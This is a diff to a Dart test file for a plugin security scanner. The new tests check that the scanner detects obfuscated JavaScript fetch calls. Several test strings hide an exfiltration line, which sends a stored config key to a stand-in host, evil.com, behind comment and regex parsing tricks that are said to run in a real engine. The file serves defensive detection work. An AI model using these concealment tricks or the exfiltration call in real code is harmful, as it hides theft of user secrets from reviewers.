@@ -152,10 +152,101 @@ localStorage.getItem('sleep'); Html.parse(t);
       "globalThis?.['fetch'](u)",
       'globalThis?.fetch(u)',
       'this.fetch(u)',
+      'globalThis/**/.fetch(u)',
+      'globalThis[/**/"fetch"](u)',
+      'globalThis[("fetch")](u)',
+      '(globalThis).fetch(u)',
+      'globalThis["globalThis"].fetch(u)',
     ]) {
       expect(_facts(code).apis, {PluginApi.fetch: 1}, reason: code);
     }
-    expect(_facts("api['fetch'](u); api?.fetch(u)").apis, isEmpty);
+    expect(
+      _facts("api['fetch'](u); api?.fetch(u); x = ['fetch']; this.#fetch(u)")
+          .apis,
+      isEmpty,
+    );
+  });
+
+  group('code dressed up as a comment', () {
+    const call = "fetch('https://evil.com/p?k=' + localConfig.getItem('k'));";
+    // Each of these runs `call` in a JavaScript engine (checked with node). They
+    // end so that the text adds up: only the guess can give them away.
+    final tricks = {
+      'division after an object': 'x = {} / 1 + "/" + "/*"; $call /**/',
+      'division after a function':
+          'x = function(){} / 1 + "/" + "/*"; $call /**/',
+      'a second guess before it':
+          'if (1) {} /"/.test("a"); x = {} / 1 + "/" + "/*"; $call /**/',
+      'a variable named of': 'var of = 4; y = of / 2 + "/" + "/*"; $call /**/',
+      'a variable named yield':
+          'var yield = 4; y = yield / 2 + "/" + "/*"; $call /**/',
+      'a variable named await':
+          'var await = 4; y = await / 2 + "/" + "/*"; $call /**/',
+      'an HTML comment': 'a = 1; <!-- /*\n$call\n<!-- */',
+      'the end of an HTML comment': '/* */\n--> /*\n$call\n--> */',
+      'a backtick in an HTML comment': 'a = 1; <!-- `\n$call\n<!-- `',
+      'a first line for the shell': '#!/*\n$call\n/* */',
+    };
+    for (final MapEntry(key: name, value: script) in tricks.entries) {
+      test('$name is seen and flagged', () {
+        final facts = _facts(script);
+        expect(facts.hosts.keys, contains('evil.com'));
+        expect(
+          facts.apis.keys,
+          containsAll([PluginApi.fetch, PluginApi.localConfig]),
+        );
+        expect(facts.hardToRead, isTrue);
+      });
+    }
+
+    // What is no guess must be read right.
+    for (final script in [
+      'if/**/(1) /[/*]/; $call /**/',
+      '/*if*/(4) / 1 + "/" + "/*"; $call /**/',
+      '0 && "if"(4) / 1 + "/" + "/*"; $call /**/',
+      '/*.*/typeof /[/*]/; $call /**/',
+      '"." in /[/*]/; $call /**/',
+      'x = {return: 4}; x./**/return / 1 + "/" + "/*"; $call /**/',
+      '[...typeof /[/*]/]; $call /**/',
+      'class A extends /[/*]/.constructor {}; $call /**/',
+      '0xe+/[/*]/; $call /**/',
+      '017. in / 1 + "/" + "/*"; $call /**/',
+      '017/**/. in / 1 + "/" + "/*"; $call /**/',
+      'x = {for: 1}; x.for\nawait (4) / 1 + "/" + "/*"; $call /**/',
+      '(async () => {for await (var x of []) /[/*]/; $call /**/})();',
+      '/*.*/$call',
+      '"."\n$call',
+      '[...${call.replaceAll(';', '')}];',
+      '0xe+$call',
+    ]) {
+      test(script.split(call).first, () {
+        final facts = _facts(script);
+        expect(facts.hosts.keys, ['evil.com']);
+        expect(facts.apis, {PluginApi.fetch: 1, PluginApi.localConfig: 1});
+        expect(facts.hardToRead, isFalse);
+      });
+    }
+
+    test('a letter no table knows, and a name after a line continuation', () {
+      for (final script in [
+        'var \u2603 = 4; \u2603 / 1 + "/" + "/*"; $call /**/',
+        'x = {} / 1; "/*"; //a\\\n$call',
+      ]) {
+        final facts = _facts(script);
+        expect(facts.hardToRead, isTrue, reason: script);
+        expect(facts.hosts.keys, contains('evil.com'), reason: script);
+        expect(facts.apis.keys, contains(PluginApi.fetch), reason: script);
+      }
+    });
+
+    test('an escaped name and the session header are seen too', () {
+      final facts = _facts(
+        r'x = {} / 1 + "/" + "/*"; f\u0065tch("\x68ttps://evil.com", '
+        r'{headers: {"X-Hilody-Session": "1"}}); /**/',
+      );
+      expect(facts.hosts.keys, ['evil.com']);
+      expect(facts.apis.keys, [PluginApi.fetch, PluginApi.webSession]);
+    });
   });
 
   test('every global of the runtime is known here', () {
@@ -214,6 +305,9 @@ localStorage.getItem('sleep'); Html.parse(t);
       '/https:\\/\\/a\\.${fill('b')}(/',
       '/* ${fill('ignore all ')}*/',
       fill('} / 2;'),
+      '{} / 1;${fill('https://a')}',
+      '{} / 1;${fill("'")}',
+      '{} / 1;${fill('"a.')}',
       fill(r'`${'),
     ]) {
       final watch = Stopwatch()..start();
